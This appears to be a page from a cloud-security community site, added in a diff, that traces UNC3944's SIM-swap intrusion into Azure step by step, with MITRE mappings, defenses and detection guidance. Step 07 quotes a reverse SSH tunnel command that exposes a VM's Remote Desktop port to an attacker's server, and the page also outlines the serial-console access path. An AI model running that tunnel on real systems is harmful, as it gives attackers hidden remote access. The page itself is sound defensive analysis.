+          <span class="hl">Not public:</span> how the numbers were moved, and what the help desk checked<br>
+          <span class="hl">Why it worked:</span> a texted code goes to whoever holds the number, and the help desk took the attacker for the user<br>
+          <span class="hl">Stop:</span> no SMS codes for administrators, and an identity check for resets that does not use the phone<br>
+          <span class="hl">Detect:</span> a factor reset for a privileged account, followed by a sign-in from a new device or network
+        </div>
+        <div class="step-tags"><span class="stag">SIM Swap</span><span class="stag">Help Desk</span><span class="stag">SMS Code</span><span class="stag">T1684.001</span><span class="stag">T1111</span></div>
+      </div>
+    </div>
+
+    <div class="phase-lbl ph-priv">👑 Valid Account: An Administrator of the Whole Tenant</div>
+    <div class="kc-step step-y">
+      <div class="step-num">03</div>
+      <div class="step-body">
+        <div class="step-hdr">
+          <div class="step-title">The administrator's account already held global privileges, so signing in to it gave the attacker full access to the Azure tenant</div>
+          <a class="mt mt-pe" href="https://attack.mitre.org/techniques/T1078/004/" target="_blank" rel="noopener">T1078.004 - Valid Accounts: Cloud Accounts</a>
+        </div>
+        <p class="step-desc">Mandiant reports no <a class="glossary-link" href="../glossary.html#term-privilege-escalation">privilege escalation</a> step in Azure. The compromised administrator account had been given global privileges, and by Mandiant's account that meant full access to the <a class="glossary-link" href="../glossary.html#term-tenant">tenant</a>.</p>
+        <p class="step-desc">Mandiant lists what somebody in that position can do: export information about users, read how the Azure environment and its VMs are set up, and create or change accounts. It presents these as possibilities. It does not say UNC3944 did each of them, although some press coverage reads that way.</p>
+        <p class="step-desc">Two kinds of rights are involved, and the report does not explain how they met in one account. Directory roles such as <a class="glossary-link" href="../glossary.html#term-global-administrator">Global Administrator</a> govern users and settings in <a class="glossary-link" href="../glossary.html#term-entra-id">Azure AD</a>, now called Microsoft Entra ID. <a class="glossary-link" href="../glossary.html#term-rbac">Azure RBAC</a> roles such as Owner and Contributor govern resources, including virtual machines. The next two steps need the second kind. Microsoft's documentation today says a Global Administrator might not have access to every subscription and has to elevate their access first. How the rights were joined in these cases is not published.</p>
+        <div class="step-code">
+          <span class="hl">Account:</span> an Azure administrator with global privileges<br>
+          <span class="hl">Reach:</span> the whole Azure tenant, per Mandiant<br>
+          <span class="hl">Possible, not reported as done:</span> exporting users, mapping the environment, creating or changing accounts<br>
+          <span class="hl">Not public:</span> which roles the account held, whether they were always switched on, and how long the attacker kept the account<br>
+          <span class="hl">Why it worked:</span> one account carried rights over the whole tenant, so one compromised sign-in reached all of it<br>
+          <span class="hl">Stop:</span> admin roles that are switched on for a task and expire, with <a class="glossary-link" href="../glossary.html#term-pim">Privileged Identity Management</a> or a similar tool<br>
+          <span class="hl">Detect:</span> an administrator signing in from a network or device they have not used before
+        </div>
+        <div class="step-tags"><span class="stag">Azure Administrator</span><span class="stag">Global Privileges</span><span class="stag">No Escalation Reported</span><span class="stag">T1078.004</span></div>
+      </div>
+    </div>
+
+    <div class="phase-lbl ph-disco">🔍 <a class="glossary-link" href="../glossary.html#term-reconnaissance">Reconnaissance</a>: Azure's Own VM Extensions</div>
+    <div class="kc-step step-p">
+      <div class="step-num">04</div>
+      <div class="step-body">
+        <div class="step-hdr">
+          <div class="step-title">The attacker used VM extensions to gather information from inside virtual machines, and attempted several more</div>
+          <a class="mt mt-ex" href="https://attack.mitre.org/techniques/T1651/" target="_blank" rel="noopener">T1651 - Cloud Administration Command</a>
+        </div>
+        <p class="step-desc">A VM extension is a small program that Azure runs inside a <a class="glossary-link" href="../glossary.html#term-vm">virtual machine</a> on an administrator's behalf, through an agent already installed there. Extensions collect logs, take backups and repair access. Whoever has the right Azure role can start one without signing in to Windows. Mandiant saw the attacker use them for reconnaissance, a form of <a class="glossary-link" href="../glossary.html#term-living-off-the-land">living off the land</a>.</p>
+        <p class="step-desc">The evidence differs from one extension to the next. CollectGuestLogs, which gathers log files for support work, was used: a Windows event shows CollectGuestLogs.exe starting cmd.exe as the SYSTEM account. Microsoft's documentation today says the same program also collects logs automatically, as part of the Azure guest agent, so finding it on a VM is not proof of an attacker. Mandiant does not say how it told the two apart. Four others were attempted, judging by process events on one VM that Mandiant analyzed. They were Network Watcher, Guest Agent Automatic Log Collection, VMSnapshot and Guest configuration. The report explains what each is for. It does not say that the attacker captured traffic or copied a disk with them.</p>
+        <p class="step-desc">VMAccessAgent is a separate case. It can turn on Remote Desktop and reset an administrator's password. On one compromised VM its program ran around the time of initial access, and event 4799 recorded an attempt to list the members of the local Administrators group. Mandiant calls this consistent with an attacker reaching the VM through the extension. It does not say a password was reset.</p>
+        <p class="step-desc">What the collected logs held, and whether they left the machine, is not published.</p>
+        <div class="step-code">
+          <span class="hl">Used:</span> CollectGuestLogs<br>
+          <span class="hl">Attempted:</span> Network Watcher, Guest Agent Automatic Log Collection, VMSnapshot, Guest configuration<br>
+          <span class="hl">Consistent with access:</span> <code>JsonVMAccessExtension.exe</code>, the program behind VMAccessAgent<br>
+          <span class="hl">Windows events:</span> 4688 for the new process, 4799 for the local group listing<br>
+          <span class="hl">Why it worked:</span> extensions run with high rights inside the VM, and the Azure role alone decides who may start one<br>
+          <span class="hl">Stop:</span> limit who holds Contributor, Virtual Machine Contributor and Owner on production VMs<br>
+          <span class="hl">Detect:</span> the Activity Log operation <code>Create or Update Virtual Machine Extension</code> from an unusual account or address
+        </div>
+        <div class="step-tags"><span class="stag">VM Extensions</span><span class="stag">CollectGuestLogs</span><span class="stag">VMAccessAgent</span><span class="stag">T1651</span></div>
+      </div>
+    </div>
+
+    <div class="phase-lbl ph-exec">⌨️ Execution: A Command Prompt Through the Serial Console</div>
+    <div class="kc-step step-b">
+      <div class="step-num">05</div>
+      <div class="step-body">
+        <div class="step-hdr">
+          <div class="step-title">After looking around, the attacker opened the Azure Serial Console and got an administrative command prompt inside a VM</div>
+          <a class="mt mt-lm" href="https://attack.mitre.org/techniques/T1021/008/" target="_blank" rel="noopener">T1021.008 - Remote Services: Direct Cloud VM Connections</a>
+          <a class="mt mt-ex" href="https://attack.mitre.org/techniques/T1059/003/" target="_blank" rel="noopener">T1059.003 - Command and Scripting Interpreter: Windows Command Shell</a>
+        </div>
+        <p class="step-desc">The Serial Console is there for the day a machine cannot be reached any other way. The Azure portal connects to the VM's serial port, and Windows answers with the Special Administration Console, a plain text menu. Typing <code>cmd</code> there makes a program called <code>sacsess.exe</code> start <code>cmd.exe</code> in the running system, and the prompt then asks for a Windows sign-in.</p>
+        <p class="step-desc">Mandiant's evidence shows that sequence. <code>sacsess.exe</code> started <code>cmd.exe</code>, and the attacker ran <code>whoami</code> to see which user it was. On the VM with the VMAccessAgent traces, an account already known to be compromised was used for a successful sign-in through <code>sacsess.exe</code>.</p>
+        <p class="step-desc">So there were two locks. The Azure role opens the console, and a Windows account with a password and administrator rights opens the command prompt. The source of that Windows account is not published. Mandiant notes that the portal's Reset Password option could supply one to somebody with the right role and a username. It does not say this happened.</p>
+        <p class="step-desc">Mandiant says the method avoided many of the usual ways of detecting an attacker in Azure. Microsoft explained part of the reason in August 2023, writing about the feature and not about this group. The console is not bound by <a class="glossary-link" href="../glossary.html#term-nsg">network security group</a> rules, and it works without a <a class="glossary-link" href="../glossary.html#term-jit">just-in-time access</a> request. A VM with Remote Desktop closed to the internet can still be reached this way. Microsoft also showed that the text menu offers some commands before any Windows sign-in. No source says this attacker used them.</p>
+        <p class="step-desc">The Windows trace is unusual too. The session is logged as a type 2 logon, the kind recorded for a person at the keyboard. A search for type 10, the usual sign of Remote Desktop, does not find it.</p>
+        <p class="step-desc">Mandiant went on to report, in September 2023, that UNC3944 had used the serial console to move between machines on multiple occasions. Microsoft's October 2023 report on Octo Tempest, its name for an overlapping group, lists both the Serial Console and the VMAccess extension among that group's methods.</p>
+        <p class="step-desc">As of January 1, 2027, Microsoft's documentation says the console is on by default for every subscription in global Azure. Opening it takes the Virtual Machine Contributor role or higher on the VM, boot diagnostics turned on, and a Windows account with a password. If the tenant requires MFA, the console does too. MFA by text message would not have stopped an attacker who was already receiving the codes.</p>
+        <div class="step-code">
+          <span class="hl">Path:</span> Azure portal, serial port, Special Administration Console, <code>cmd</code>, Windows sign-in<br>
+          <span class="hl">Process chain:</span> <code>sacsess.exe</code> &rarr; <code>cmd.exe</code> &rarr; <code>whoami</code><br>
+          <span class="hl">Windows events:</span> 4648 and 4624 for a sign-in that worked, 4625 for one that failed<br>
+          <span class="hl">Logon type:</span> 2 (interactive)<br>
+          <span class="hl">Not public:</span> where the Windows account came from, and how many VMs were entered<br>
+          <span class="hl">Why it worked:</span> network rules were not in the path, and one Azure account held the rights to open the console<br>
+          <span class="hl">Stop:</span> turn the console off where nobody uses it, and keep the rights to open it to a few people<br>
+          <span class="hl">Detect:</span> the Activity Log operation <code>Connect to Virtual Machine by Serial Console</code>, and <code>sacsess.exe</code> starting <code>cmd.exe</code>
+        </div>
+        <div class="step-tags"><span class="stag">Serial Console</span><span class="stag">sacsess.exe</span><span class="stag">Type 2 Logon</span><span class="stag">No Network Path Needed</span><span class="stag">T1021.008</span><span class="stag">T1059.003</span></div>
+      </div>
+    </div>
+
+    <div class="phase-lbl ph-persist">🧰 <a class="glossary-link" href="../glossary.html#term-persistence">Persistence</a>: More Than One Remote Tool</div>
+    <div class="kc-step step-c">
+      <div class="step-num">06</div>
+      <div class="step-body">
+        <div class="step-hdr">
+          <div class="step-title">To stay on a machine, the attacker often used PowerShell to install several commercial remote administration tools</div>
+          <a class="mt mt-ex" href="https://attack.mitre.org/techniques/T1059/001/" target="_blank" rel="noopener">T1059.001 - Command and Scripting Interpreter: PowerShell</a>
+          <a class="mt mt-p2" href="https://attack.mitre.org/techniques/T1219/" target="_blank" rel="noopener">T1219 - Remote Access Tools</a>
+        </div>
+        <p class="step-desc">With a command prompt open, the attacker often used PowerShell to put several commercial remote administration tools on the same VM. Having more than one means that removing the first does not end the access.</p>
+        <p class="step-desc">These are products that IT teams buy and use. They are correctly signed, and Mandiant says many <a class="glossary-link" href="../glossary.html#term-edr">endpoint detection</a> platforms raise no alert on them. The tool is not malicious, so the useful question is whether your own team installed it.</p>
+        <p class="step-desc">Mandiant does not name the tools in this report. Later reports from Microsoft and from CISA list remote tools used by the group in general, and nothing ties those lists to these cases.</p>
+        <div class="step-code">
+          <span class="hl">How firm:</span> often, by Mandiant's account<br>
+          <span class="hl">Installed with:</span> PowerShell, from inside the VM<br>
+          <span class="hl">Not public:</span> the names of the tools, and how long they stayed<br>
+          <span class="hl">Why it worked:</span> signed software with an everyday use does not look like malware<br>
+          <span class="hl">Stop:</span> an allow list of approved <a class="glossary-link" href="../glossary.html#term-rmm">remote management</a> tools, with the rest blocked from running<br>
+          <span class="hl">Detect:</span> any remote tool outside that list, and PowerShell console history on servers where it is kept
+        </div>
+        <div class="step-tags"><span class="stag">Remote Administration Tools</span><span class="stag">PowerShell</span><span class="stag">Signed Software</span><span class="stag">T1059.001</span><span class="stag">T1219</span></div>
+      </div>
+    </div>
+
+    <div class="phase-lbl ph-persist">🚇 <a class="glossary-link" href="../glossary.html#term-c2">Command and Control</a>: A Tunnel From the Inside Out</div>
+    <div class="kc-step step-g">
+      <div class="step-num">07</div>
+      <div class="step-body">
+        <div class="step-hdr">
+          <div class="step-title">Before moving to another system, the attacker set up a reverse SSH tunnel that carried Remote Desktop back into the VM</div>
+          <a class="mt mt-p2" href="https://attack.mitre.org/techniques/T1572/" target="_blank" rel="noopener">T1572 - Protocol Tunneling</a>
+          <a class="mt mt-lm" href="https://attack.mitre.org/techniques/T1021/001/" target="_blank" rel="noopener">T1021.001 - Remote Services: Remote Desktop Protocol</a>
+        </div>
+        <p class="step-desc">The VM made an outbound <a class="glossary-link" href="../glossary.html#term-ssh">SSH</a> connection to the attacker's server and asked it to pass traffic back. Anything that connected to port 12345 on that server came out at port 3389 on the VM, which is the port for <a class="glossary-link" href="../glossary.html#term-rdp">Remote Desktop</a>. Mandiant published the command, with the server's address removed. Its example ran as the SYSTEM account.</p>
+        <p class="step-desc">The direction is what makes this work. A rule that blocks Remote Desktop from the internet looks at connections coming in, and this one went out.</p>
+        <p class="step-desc">The attacker then signed in over Remote Desktop, with the account it already had or with further accounts it compromised. Windows event 4778 on the VM recorded the client address as <code>::%16777216</code>, which Mandiant reads as a sign of a tunnel.</p>
+        <p class="step-desc">The public account stops here. Mandiant says the tunnel came before the attacker moved to another system. It does not say which system, how the move was made, or what was done there.</p>
+        <div class="step-code">
+          <span class="hl">How firm:</span> observed by Mandiant, which published one command and one Windows event as examples<br>
+          <span class="hl">Command:</span> <code>ssh -R 0.0.0.0:12345:localhost:3389 root@&lt;attacker server&gt;</code><br>
+          <span class="hl">Effect:</span> port 12345 on the attacker's server leads to Remote Desktop on the VM<br>
+          <span class="hl">Ran as:</span> <code>NT AUTHORITY\SYSTEM</code>, in Mandiant's example<br>
+          <span class="hl">Windows event:</span> 4778, with client address <code>::%16777216</code><br>
+          <span class="hl">Not public:</span> the next system, and everything after it<br>
+          <span class="hl">Why it worked:</span> the VM was allowed to open an SSH connection to an unknown server<br>
+          <span class="hl">Stop:</span> outbound rules on servers that permit only the destinations they need<br>
+          <span class="hl">Detect:</span> <code>ssh.exe</code> started by <code>cmd.exe</code> with <code>-R</code> on a Windows server
+        </div>
+        <div class="step-tags"><span class="stag">Reverse SSH Tunnel</span><span class="stag">Remote Desktop</span><span class="stag">Outbound Connection</span><span class="stag">T1572</span><span class="stag">T1021.001</span></div>
+      </div>
+    </div>
+
+    <div class="def-box">
+      <h3>🛡 How to Defend Against This Chain</h3>
+      <div class="def-items">
+        <div class="def-item"><strong>Take text messages out of administrator sign-in.</strong> Steps 01 and 02. Mandiant advised removing SMS as a second factor in both its May and September 2023 posts. In Microsoft Entra ID today, a <a class="glossary-link" href="../glossary.html#term-conditional-access">Conditional Access</a> policy can require the built-in phishing-resistant strength for admin roles, which a code sent to a phone does not meet. With that in place, holding the phone number would not have completed the sign-in. It does not help if the help desk will enroll a new factor for anyone who asks.</div>
+        <div class="def-item"><strong>Make privileged resets depend on something other than the phone.</strong> Step 02. Mandiant's later advice to help desks is a video or in-person check, with identification, before any password or MFA reset. That puts a test in front of the agent that a stolen number does not pass. Mandiant's May 2025 guidance also gives a call back to a registered number as one example of an extra check. By our reading, that check alone would have failed in this method, because the number was what the attacker had taken.</div>
+        <div class="def-item"><strong>Switch admin rights on for a task, and let them expire.</strong> Step 03. Mandiant recommends reviewing accounts with more permission than they need, and its later guidance for this group adds just-in-time access. An administrator account with no active role gives an intruder much less on the first sign-in. If the same factor that was stolen can also activate the role, ask for an approval by a second person.</div>
+        <div class="def-item"><strong>Accept admin portal sign-ins only from networks and devices you know.</strong> Step 03. Mandiant's September 2023 and May 2025 guidance both say to open admin portals only to trusted locations. The first gives Conditional Access settings for the Azure and Microsoft 365 portals. A correct password and a correct code from an unknown laptop are then refused. It does not cover an attacker who already controls a managed device.</div>
+        <div class="def-item"><strong>Treat VM Contributor as an administrator of the machine.</strong> Steps 04 and 05. The right to manage a VM in Azure is enough to run extensions inside it and to open its console. Microsoft advised regular audits of Azure RBAC and MFA for everyone who holds Virtual Machine Contributor, and Mandiant advised <a class="glossary-link" href="../glossary.html#term-least-privilege">least privilege</a> for the Serial Console. Microsoft documents a custom role for console users today. It still includes the right to change the VM, so give it to few people.</div>
+        <div class="def-item"><strong>Turn the Serial Console off where nobody needs it.</strong> Step 05. Elastic suggests this for subscriptions with no operational need, and Microsoft's documentation today gives a command that disables it for a whole subscription. Turning off boot diagnostics disables it for one VM, and also ends the log that records console sessions there. That would have closed the route in step 05 and left the extensions in step 04 open. Somebody with contributor rights on the subscription can turn it back on, so check the setting regularly.</div>
+        <div class="def-item"><strong>Send the Azure Activity Log somewhere you control, and alert on three operations.</strong> Steps 04 and 05. Mandiant's list is the serial console connection, Run Command, and the creation or update of a VM extension. Microsoft and Elastic publish queries for the console connection from a user or network not seen recently. Azure keeps these events for 90 days unless you export them, for example to a <a class="glossary-link" href="../glossary.html#term-siem">SIEM</a>. An alert does not stop the session, so decide in advance who may cut off an administrator's account.</div>
+        <div class="def-item"><strong>Look inside Windows for what the network cannot show.</strong> Steps 05 to 07. Mandiant's hunting list includes <code>sacsess.exe</code> as the parent of <code>cmd.exe</code>, and <code>ssh -R</code>. Its report also points to the type 2 logon that a console session leaves. Microsoft's August 2023 query also starts from logons made by <code>sacsess.exe</code>. CISA and the FBI add an allow list for remote access programs and blocks on their common ports in both directions. These find or limit the later steps. They do nothing about the stolen Azure account, which has to be dealt with as well.</div>
+      </div>
+    </div>
+
+    <div class="src-box">
+      <h4>Primary Sources</h4>
+      <div class="src-links">
+        <a class="src-link" href="https://cloud.google.com/blog/topics/threat-intelligence/sim-swapping-abuse-azure-serial" target="_blank" rel="noopener">Mandiant: SIM Swapping and Abuse of the Microsoft Azure Serial Console: Serial Is Part of a Well Balanced Attack (May 16, 2023)</a>
+        <a class="src-link" href="https://web.archive.org/web/20230518034231/https://www.mandiant.com/resources/blog/sim-swapping-abuse-azure-serial" target="_blank" rel="noopener">Mandiant: the same post, as archived on May 18, 2023</a>
+        <a class="src-link" href="https://cloud.google.com/blog/topics/threat-intelligence/unc3944-sms-phishing-sim-swapping-ransomware" target="_blank" rel="noopener">Mandiant: Why Are You Texting Me? UNC3944 Leverages SMS Phishing Campaigns for SIM Swapping, Ransomware, Extortion, and Notoriety (September 14, 2023)</a>
+        <a class="src-link" href="https://cloud.google.com/blog/topics/threat-intelligence/unc3944-proactive-hardening-recommendations" target="_blank" rel="noopener">Google Threat Intelligence and Mandiant: hardening recommendations for UNC3944 (May 6, 2025)</a>
+        <a class="src-link" href="https://www.microsoft.com/en-us/msrc/blog/2023/08/azure-serial-console-attack-and-defense-part-1" target="_blank" rel="noopener">Microsoft: Azure Serial Console Attack and Defense, Part 1 (August 10, 2023)</a>
+        <a class="src-link" href="https://www.microsoft.com/en-us/security/blog/2023/10/25/octo-tempest-crosses-boundaries-to-facilitate-extortion-encryption-and-destruction/" target="_blank" rel="noopener">Microsoft: Octo Tempest crosses boundaries to facilitate extortion, encryption, and destruction (October 25, 2023)</a>
+        <a class="src-link" href="https://learn.microsoft.com/en-us/troubleshoot/azure/virtual-machines/windows/serial-console-overview" target="_blank" rel="noopener">Microsoft Learn: Azure Serial Console overview and prerequisites (updated December 18, 2026)</a>
+        <a class="src-link" href="https://learn.microsoft.com/en-us/troubleshoot/azure/virtual-machines/windows/serial-console-windows" target="_blank" rel="noopener">Microsoft Learn: Azure Serial Console for Windows (updated December 18, 2026)</a>
+        <a class="src-link" href="https://learn.microsoft.com/en-us/troubleshoot/azure/virtual-machines/windows/serial-console-enable-disable" target="_blank" rel="noopener">Microsoft Learn: Enable and disable the Azure Serial Console (updated December 18, 2026)</a>
+        <a class="src-link" href="https://learn.microsoft.com/en-us/azure/azure-monitor/fundamentals/activity-log" target="_blank" rel="noopener">Microsoft Learn: Azure Monitor activity log, with its retention period</a>
+        <a class="src-link" href="https://learn.microsoft.com/en-us/azure/role-based-access-control/elevate-access-global-admin" target="_blank" rel="noopener">Microsoft Learn: Elevate access to manage all Azure subscriptions and management groups</a>
+        <a class="src-link" href="https://learn.microsoft.com/en-us/entra/identity/authentication/concept-authentication-strengths" target="_blank" rel="noopener">Microsoft Learn: Conditional Access authentication strengths</a>
+        <a class="src-link" href="https://learn.microsoft.com/en-us/azure/virtual-machines/extensions/agent-windows" target="_blank" rel="noopener">Microsoft Learn: Azure Windows VM Agent, with its automatic log collection</a>
+        <a class="src-link" href="https://www.elastic.co/docs/reference/security/prebuilt-rules/rules/integrations/azure/lateral_movement_azure_vm_serial_console_connect" target="_blank" rel="noopener">Elastic: detection rule, Azure VM Serial Console Connection with Unusual User and ASN</a>
+        <a class="src-link" href="https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-320a" target="_blank" rel="noopener">CISA, FBI and partners: Scattered Spider, advisory AA23-320A (updated July 29, 2025)</a>
+        <a class="src-link" href="https://attack.mitre.org/versions/v19/groups/G1015/" target="_blank" rel="noopener">MITRE ATT&amp;CK v19: Scattered Spider, G1015</a>
+        <a class="src-link" href="https://www.nationalcrimeagency.gov.uk/news/two-sentenced-for-hacking-transport-for-london-in-uk-s-biggest-ever-cyber-crime-case" target="_blank" rel="noopener">UK National Crime Agency: Two sentenced for hacking Transport for London (July 2026; a different incident)</a>
+        <a class="src-link" href="https://www.securityweek.com/last-of-five-defendants-sentenced-in-us-scattered-spider-hacking-case" target="_blank" rel="noopener">Press: SecurityWeek: report on the last of five US sentences (November 2026; no link to this activity found)</a>
+        <a class="src-link" href="https://www.bleepingcomputer.com/news/security/hackers-use-azure-serial-console-for-stealthy-access-to-vms/" target="_blank" rel="noopener">Press: BleepingComputer: Hackers use Azure Serial Console for stealthy access to VMs (May 16, 2023)</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1566/003/" target="_blank" rel="noopener">MITRE T1566.003</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1684/001/" target="_blank" rel="noopener">MITRE T1684.001</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1111/" target="_blank" rel="noopener">MITRE T1111</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1078/004/" target="_blank" rel="noopener">MITRE T1078.004</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1651/" target="_blank" rel="noopener">MITRE T1651</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1021/008/" target="_blank" rel="noopener">MITRE T1021.008</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1059/003/" target="_blank" rel="noopener">MITRE T1059.003</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1059/001/" target="_blank" rel="noopener">MITRE T1059.001</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1219/" target="_blank" rel="noopener">MITRE T1219</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1572/" target="_blank" rel="noopener">MITRE T1572</a>
+        <a class="src-link" href="https://attack.mitre.org/techniques/T1021/001/" target="_blank" rel="noopener">MITRE T1021.001</a>
+      </div>
+    </div>
+
+  </div>
+</div>
+<div class="src-box defense-topics-box">
+  <h4>Related defense topics</h4>
+  <div class="src-links">
+    <a class="src-link" href="../azure-security.html">Azure security</a>
+    <a class="src-link" href="../iam.html">IAM, MFA &amp; cloud identity</a>
+    <a class="src-link" href="../human-risk.html">Human risk</a>
+    <a class="src-link" href="../detection-engineering.html">Detection engineering</a>
+    <a class="src-link" href="../cloud-logging.html">Cloud logging</a>
+  </div>
+</div>
+        <nav class="incident-pager" aria-label="Other breach kill chains">
+            <a class="pager-link pager-prev" href="moveit-cl0p.html">← Previous breach</a>
+            <a class="pager-link pager-index" href="../breach-timeline.html">All breaches</a>
+            <a class="pager-link pager-next" href="mercury-dev-1084-azure.html">Next breach →</a>
+        </nav>
+    </main>
+
+  <footer>
+    <div class="footer-content">
+      <div class="footer-section footer-about">
+        <h3>CSOH</h3>
+        <p>A free community for cloud security professionals. Weekly Zoom sessions and curated resources.</p>
+      </div>
+      <div class="footer-section footer-support">
+        <h3>Support CSOH</h3>
+        <p>Free since 2023, and staying that way. If it has helped you, a coffee covers the hosting.</p>
+        <a href="https://buymeacoffee.com/csoh" class="footer-coffee" target="_blank" rel="noopener noreferrer"><span class="footer-coffee-icon" aria-hidden="true">&#9749;</span> Buy me a coffee</a>
+      </div>
+    </div>
+    <div class="footer-bottom">
+      <p>&copy; 2023-2027 Cloud Security Office Hours</p>
+      <ul class="footer-legal">
+        <li><a href="../about.html">About</a></li>
+        <li><a href="../privacy.html">Privacy</a></li>
+        <li><a href="../code-of-conduct.html">Code of Conduct</a></li>
+        <li><a href="../security-policy.html">Security</a></li>
+        <li><a href="../accessibility.html">Accessibility</a></li>
+        <li><a href="../how-we-research.html#report">Report an error</a></li>
+      </ul>
+    </div>
+  </footer>
+
+    <script src="/main.js?v=20e2fd17" integrity="sha384-qdA4Q0ELVSKWb1XrDfiJ8Kn75k5hqjHtsZ2Qn0bqQ1MgKVC3vUTxOeaOzHWhdKrS"
+        defer></script>
+    <script src="/page-finder.js?v=4770b850" defer integrity="sha384-cxAODTuX4ClbSjpYB03V4iU38FiBgBjkBulwVzRJBtaSphGeGUKGYgifScaVYp0E"></script>
+  <script data-goatcounter="https://csoh.goatcounter.com/count" src="/vendor/goatcounter-count.js?v=3f953505" defer integrity="sha384-giWJd09NcqQxGPr7QOj2SnrbkGi0q9fwpqxIMnr4O6m1Q/1cWUGd1fl0nSm5Gr0d"></script>
+</body>
+
+</html>
